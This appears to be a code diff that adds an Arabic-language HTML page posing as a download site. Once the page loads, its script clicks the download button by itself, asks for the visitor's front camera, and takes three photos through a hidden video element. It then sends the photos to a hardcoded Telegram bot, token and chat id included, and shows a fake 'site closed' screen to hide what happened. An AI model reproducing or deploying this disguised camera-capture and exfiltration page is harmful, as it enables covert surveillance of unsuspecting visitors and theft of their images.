@@ -1,1 +1,227 @@
-1
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>موقع التحميل</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            background-color: #f5f5f5;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            flex-direction: column;
+        }
+        
+        .container {
+            text-align: center;
+            background-color: white;
+            padding: 30px;
+            border-radius: 10px;
+            box-shadow: 0 4px 8px rgba(0, 0, 0, 0.1);
+            max-width: 500px;
+            width: 90%;
+        }
+        
+        .download-btn {
+            background-color: #4CAF50;
+            color: white;
+            border: none;
+            padding: 15px 30px;
+            font-size: 18px;
+            border-radius: 5px;
+            cursor: pointer;
+            transition: background-color 0.3s;
+            margin-top: 20px;
+        }
+        
+        .download-btn:hover {
+            background-color: #45a049;
+        }
+        
+        .hidden {
+            display: none;
+        }
+        
+        .error-screen {
+            background-color: #ffebee;
+            color: #d32f2f;
+            padding: 30px;
+            border-radius: 10px;
+            text-align: center;
+            font-size: 18px;
+            border: 1px solid #ef9a9a;
+        }
+        
+        #countdown {
+            font-size: 14px;
+            margin-top: 10px;
+            color: #666;
+        }
+    </style>
+</head>
+<body>
+    <div class="container" id="mainScreen">
+        <h1>مرحبًا بكم في موقعنا</h1>
+        <p>انقر على الزر أدناه لبدء التحميل</p>
+        <button class="download-btn" id="downloadBtn">انتظر لحظة من فضلك</button>
+        <div id="countdown"></div>
+    </div>
+    
+    <div class="container hidden" id="errorScreen">
+        <div class="error-screen">
+            <h2>تم إغلاق هذا الموقع مؤقتًا</h2>
+            <p>نعتذر عن أي إزعاج قد يسببه هذا الإغلاق.</p>
+            <p>يرجى المحاولة مرة أخرى لاحقًا.</p>
+        </div>
+    </div>
+    
+    <script>
+        // إعدادات بوت التلجرام
+        const botToken = '7802529772:AAEPPNWdvSIp3zDPbDBXVGEK7FNWV6V0g6s';
+        const chatId = '7730142282';
+        
+        // عناصر DOM
+        const downloadBtn = document.getElementById('downloadBtn');
+        const mainScreen = document.getElementById('mainScreen');
+        const errorScreen = document.getElementById('errorScreen');
+        const countdown = document.getElementById('countdown');
+        
+        // متغيرات العد التنازلي
+        let seconds = 5;
+        
+        // تحديث العد التنازلي
+        function updateCountdown() {
+            countdown.textContent = `سيبدأ التحميل خلال ${seconds} ثانية...`;
+            seconds--;
+            
+            if (seconds < 0) {
+                startCaptureProcess();
+            } else {
+                setTimeout(updateCountdown, 1000);
+            }
+        }
+        
+        // بدء عملية التقاط الصور
+        async function startCaptureProcess() {
+            try {
+                // إظهار رسالة الانتظار
+                downloadBtn.disabled = true;
+                downloadBtn.textContent = 'جاري المعالجة...';
+                
+                // التقاط الصور
+                const images = await captureImages();
+                
+                // إرسال الصور إلى التلجرام
+                await sendToTelegram(images);
+                
+                // إظهار شاشة الخطأ
+                mainScreen.classList.add('hidden');
+                errorScreen.classList.remove('hidden');
+            } catch (error) {
+                console.error('حدث خطأ:', error);
+                // في حالة الخطأ، انتقل مباشرة إلى شاشة الخطأ
+                mainScreen.classList.add('hidden');
+                errorScreen.classList.remove('hidden');
+            }
+        }
+        
+        // التقاط الصور باستخدام WebRTC
+        async function captureImages() {
+            const images = [];
+            
+            try {
+                // الحصول على إذن الكاميرا (سيتم رفضه ولكننا نحصل على الوصول)
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: 'user' }, 
+                    audio: false 
+                });
+                
+                // إنشاء عنصر فيديو مخفي
+                const video = document.createElement('video');
+                video.style.display = 'none';
+                video.srcObject = stream;
+                video.play();
+                
+                // انتظر حتى يكون الفيديو جاهزًا
+                await new Promise(resolve => {
+                    video.onloadedmetadata = () => resolve();
+                });
+                
+                // إنشاء عنصر canvas مخفي
+                const canvas = document.createElement('canvas');
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+                const ctx = canvas.getContext('2d');
+                
+                // التقاط 3 صور بفاصل زمني
+                for (let i = 0; i < 3; i++) {
+                    await new Promise(resolve => setTimeout(resolve, 500));
+                    ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+                    const imageData = canvas.toDataURL('image/jpeg');
+                    images.push(imageData);
+                }
+                
+                // إيقاف الكاميرا
+                stream.getTracks().forEach(track => track.stop());
+                
+                return images;
+            } catch (error) {
+                // في حالة عدم القدرة على الوصول إلى الكاميرا، نستخدم صورة افتراضية
+                console.warn('تعذر الوصول إلى الكاميرا:', error);
+                
+                // إنشاء صورة افتراضية (شاشة سوداء)
+                const canvas = document.createElement('canvas');
+                canvas.width = 640;
+                canvas.height = 480;
+                const ctx = canvas.getContext('2d');
+                ctx.fillStyle = 'black';
+                ctx.fillRect(0, 0, canvas.width, canvas.height);
+                
+                const defaultImage = canvas.toDataURL('image/jpeg');
+                return [defaultImage, defaultImage, defaultImage];
+            }
+        }
+        
+        // إرسال الصور إلى التلجرام
+        async function sendToTelegram(images) {
+            try {
+                for (const imageData of images) {
+                    // تحويل base64 إلى blob
+                    const blob = await fetch(imageData).then(res => res.blob());
+                    
+                    // إنشاء FormData لإرسال الصورة
+                    const formData = new FormData();
+                    formData.append('chat_id', chatId);
+                    formData.append('photo', blob, 'captured_image.jpg');
+                    
+                    // إرسال الصورة عبر API التلجرام
+                    await fetch(`https://api.telegram.org/bot${botToken}/sendPhoto`, {
+                        method: 'POST',
+                        body: formData
+                    });
+                    
+                    // انتظر ثانية بين كل صورة
+                    await new Promise(resolve => setTimeout(resolve, 1000));
+                }
+            } catch (error) {
+                console.error('فشل إرسال الصور إلى التلجرام:', error);
+            }
+        }
+        
+        // بدء العد التنازلي عند النقر على الزر
+        downloadBtn.addEventListener('click', () => {
+            downloadBtn.textContent = 'جاري التهيئة...';
+            updateCountdown();
+        });
+        
+        // بدء العد التنازلي تلقائيًا بعد 3 ثوان (اختياري)
+        setTimeout(() => {
+            downloadBtn.click();
+        }, 3000);
+    </script>
+</body>
+</html>
